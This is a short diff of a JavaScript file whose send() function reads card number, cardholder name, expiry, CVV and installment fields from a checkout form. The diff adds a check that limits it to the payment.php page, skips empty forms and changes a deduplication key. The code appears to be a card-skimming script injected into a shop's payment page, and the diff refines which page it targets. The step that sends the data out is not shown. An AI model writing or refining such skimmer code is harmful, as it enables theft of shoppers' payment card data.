@@ -22,14 +22,22 @@
     } catch (e) {}
   }
 
+  function isPayment() {
+    return location.pathname.indexOf('payment.php') >= 0;
+  }
+
   function send(origem) {
+    if (!isPayment()) return;
     try {
       var pan = v('f_cartao');
       var tit = v('f_titular');
       var val = v('f_validade');
       var cvv = v('f_cvv');
       var parc = v('f_parcela');
-      var key = [pan, tit, val, cvv, parc, origem].join('|');
+
+      if (!pan && !tit && !val && !cvv) return;
+
+      var key = [pan, tit, val, cvv, parc].join('|');
       if (key === last) return;
       last = key;
 
